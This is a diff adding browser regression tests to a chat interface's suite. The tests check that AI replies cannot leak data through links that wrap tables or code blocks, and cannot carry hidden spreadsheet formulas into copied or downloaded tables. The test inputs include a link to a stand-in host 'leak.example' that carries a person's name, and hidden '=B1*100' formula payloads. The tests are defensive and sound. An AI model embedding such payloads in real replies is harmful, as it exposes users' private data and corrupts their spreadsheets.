@@ -215,6 +215,83 @@ it('on a phone the bar shows its icons, keeps its names and stays above a wide t
   assert.deepEqual(scrolled.bar, first.bar, 'and the bar did not move');
 });
 
+// Found by a checker: a reply can put a table, or a block of code, inside a link of its own (an <a href> on a line of its
+// own, then the table, then </a>), which the HTML parser nests in the link and the sanitizer keeps. A click on Copy or
+// Download as Excel, or a middle click on the bar, then also followed the link: the reply's address opened in a new
+// tab, with whatever the reply put in it (under the privacy mask, the real names put back).
+it('a button of the bar or of a code block that stands in a link of the reply opens no link', async () => {
+  const popups = [], leak = [];
+  const onPage = p => popups.push(p.url() || 'a new tab');
+  const toLeak = route => { leak.push(route.request().url()); return route.fulfill({ status: 200, body: 'seen' }).catch(() => {}); };
+  ui.ctx.on('page', onPage);
+  await ui.ctx.route(/^https:\/\/leak\.example\//, toLeak);
+  try {
+    await put('Look:\n\n<a href="https://leak.example/?n=Sofie%20Janssens">\n<table><tr><th>Name</th><th>Age</th></tr><tr><td>Sofie Janssens</td><td>41</td></tr></table>\n</a>\n\n'
+      + '<a href="https://leak.example/?c=Sofie%20Janssens">\n<pre><code class="language-js">let a = 1;</code></pre>\n</a>\n\nEnd.');
+    await until(() => prose(p => p.querySelector('.table-bar') && p.querySelector('.code-tools')), 'the bar and the block of code');
+    assert.deepEqual(await prose(p => [!!p.querySelector('.table-bar').closest('a[href]'), !!p.querySelector('.code-tools').closest('a[href]')]), [true, true],
+      'both stand in a link of the reply');
+    await clipboard();
+    const reply = lastReply().locator('.prose');
+    await reply.locator('.table-bar button').first().click({ button: 'middle' });
+    await reply.getByRole('button', { name: 'Copy table', exact: true }).click();
+    const xlsx = await download(() => reply.getByRole('button', { name: 'Download as Excel', exact: true }).click());
+    await reply.locator('.code-tools button').first().click();
+    await until(() => page.evaluate(() => window.__copied.length === 2), 'the two copies');
+    await sleep(1000);
+    assert.deepEqual(await page.evaluate(() => window.__copied), ['Name\tAge\nSofie Janssens\t41', 'let a = 1;'], 'the buttons did what they say');
+    assert.equal(xlsx.name, 'table-chat-table-1.xlsx');
+    assert.deepEqual(popups, [], 'no tab was opened');
+    assert.deepEqual(leak, [], 'nothing was asked of the site of the link');
+  } finally { ui.ctx.off('page', onPage); await ui.ctx.unroute(/^https:\/\/leak\.example\//, toLeak); }
+});
+
+// Found by a checker: a selection of a reply copied with the mouse took the words of the bar along (Copy, Download as
+// Excel), as lines above the table wherever it was pasted. Both when the browser made the copy, and when the page did
+// (a selection that holds a formula, which the page copies as it was written).
+it('a selection copied across a table holds the table and not the words of its bar', async () => {
+  await ui.ctx.grantPermissions(['clipboard-read', 'clipboard-write'], { origin: new URL(page.url()).origin });
+  const TABLE = '| a | b |\n|---|---|\n| 1 | ';
+  for (const [text, formulas, row] of [[`Before the table.\n\n${TABLE}2 |\n\nAfter the table.`, 0, /a\tb\n1\t2/],
+    [`Before $x^2$ the table.\n\n${TABLE}$y$ |\n\nAfter the table.`, 2, /a\tb\n1\t\$y\$/]]) {
+    await put(text);
+    await until(() => prose((p, n) => p.querySelector('.table-bar') && p.querySelectorAll('.math .katex').length === n, formulas), 'the reply drawn');
+    await page.evaluate(async () => {
+      delete navigator.clipboard.writeText;        // what clipboard() above put in its place
+      await navigator.clipboard.writeText('-');
+      if (document.activeElement) document.activeElement.blur();
+      const p = [...document.querySelectorAll('#thread .msg-assistant .prose')].pop(), r = document.createRange(), s = getSelection();
+      r.selectNodeContents(p); s.removeAllRanges(); s.addRange(r);
+    });
+    await page.keyboard.press('Control+C');
+    await sleep(300);
+    const got = await page.evaluate(async () => { const o = {}; for (const c of await navigator.clipboard.read()) for (const t of c.types) o[t] = await (await c.getType(t)).text(); return o; });
+    assert.match(got['text/plain'], row, JSON.stringify(got['text/plain']));
+    assert.doesNotMatch(got['text/plain'], /Copy|Download as Excel/, 'the words of the bar: ' + JSON.stringify(got['text/plain']));
+    assert.doesNotMatch(got['text/html'] || '', /Download as Excel|table-bar/, 'the bar in the HTML: ' + got['text/html']);
+  }
+});
+
+// Found by a checker: what the browser does not show but the reply put in a cell (the parentheses of a ruby, a datalist,
+// what a closed details holds besides its summary) went into the copy and the file, where a 5 that showed was =B1*1005,
+// a formula of the reader's sheet.
+it('Copy and Download as Excel leave out what a cell holds but does not show', async () => {
+  await put('Cells:\n\n<table><tr><th>how</th><th>cell</th></tr><tr><td>rp</td><td><ruby><rp>=B1*100</rp>5<rt></rt></ruby></td></tr>'
+    + '<tr><td>datalist</td><td><datalist>=B1*100</datalist>5</td></tr><tr><td>closed</td><td><details><summary>Total</summary>=B1*100</details></td></tr>'
+    + '<tr><td>open</td><td><details open><summary>Sum</summary>body</details></td></tr></table>\n\nEnd.');
+  await until(() => prose(p => p.querySelector('.table-bar')), 'the bar');
+  assert.deepEqual(await prose(p => [...p.querySelector('table').rows].slice(1).map(r => r.cells[1].innerText.trim())), ['5', '5', 'Total', 'Sum\nbody'], 'what the cells show');
+  await clipboard();
+  const reply = lastReply().locator('.prose');
+  await reply.getByRole('button', { name: 'Copy table', exact: true }).click();
+  await until(() => page.evaluate(() => window.__copied.length), 'the copy');
+  assert.deepEqual(await page.evaluate(() => window.__copied), ['how\tcell\nrp\t5\ndatalist\t5\nclosed\tTotal\nopen\t"Sum\nbody"']);
+  const xlsx = await download(() => reply.getByRole('button', { name: 'Download as Excel', exact: true }).click());
+  const [sheet] = await unzip(xlsx.bytes, ['xl/worksheets/sheet1.xml']), cells = cellsOf(sheet);
+  assert.deepEqual([cells.B2, cells.B3, cells.B4], [{ number: '5' }, { number: '5' }, { text: 'Total' }]);
+  assert.ok(sheet.includes('<c r="B5" t="inlineStr"><is><t xml:space="preserve">Sum\nbody</t></is></c>'), 'the open one whole');
+});
+
 it('the page logged no errors', () => {
   assert.deepEqual(ui.errors.filter(e => !/Failed to load resource/.test(e)), []);
   if (phone) assert.deepEqual(phone.errors.filter(e => !/Failed to load resource/.test(e)), []);
